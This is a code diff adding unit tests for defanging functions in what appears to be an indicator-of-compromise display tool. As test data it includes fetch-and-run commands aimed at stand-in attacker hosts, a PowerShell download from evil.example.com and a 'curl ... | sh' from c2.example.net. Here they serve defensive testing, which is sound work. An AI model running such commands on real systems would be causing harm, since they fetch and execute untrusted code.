@@ -1,7 +1,26 @@
 import { test } from 'node:test';
 import { strict as assert } from 'node:assert';
-import { renderIocValue, locLabel, forEachNamedFunction, sanitizeTerminal } from '../src/util';
+import { renderIocValue, locLabel, forEachNamedFunction, sanitizeTerminal, defangText } from '../src/util';
 import { parseCode } from '../src/parser';
+
+test('defangText: defangs embedded URL and IP, leaves the rest of the command intact', () => {
+  assert.equal(
+    defangText('powershell -nop iwr http://evil.example.com/p -OutFile a.exe'),
+    'powershell -nop iwr hxxp[://]evil[.]example[.]com/p -OutFile a.exe');
+  assert.equal(defangText('ping 8.8.8.8 -n 1'), 'ping 8[.]8[.]8[.]8 -n 1');
+  assert.equal(defangText('npm run build v1.2'), 'npm run build v1.2'); // nothing network-like
+});
+
+test('renderIocValue: defangs network substrings inside free-text IOC types', () => {
+  assert.equal(
+    renderIocValue('suspicious-command', 'curl http://c2.example.net/x | sh', true),
+    'curl hxxp[://]c2[.]example[.]net/x | sh');
+  assert.equal(
+    renderIocValue('suspicious-command', 'curl http://c2.example.net/x | sh', false),
+    'curl http://c2.example.net/x | sh');
+  // credential/opaque types are not free-text and must pass through untouched
+  assert.equal(renderIocValue('evm-address', '0xabc', true), '0xabc');
+});
 
 test('sanitizeTerminal: escapes ESC, BEL, and other control bytes to visible form', () => {
   assert.equal(sanitizeTerminal('\x1b[31mred\x1b[0m'), '\\x1b[31mred\\x1b[0m');
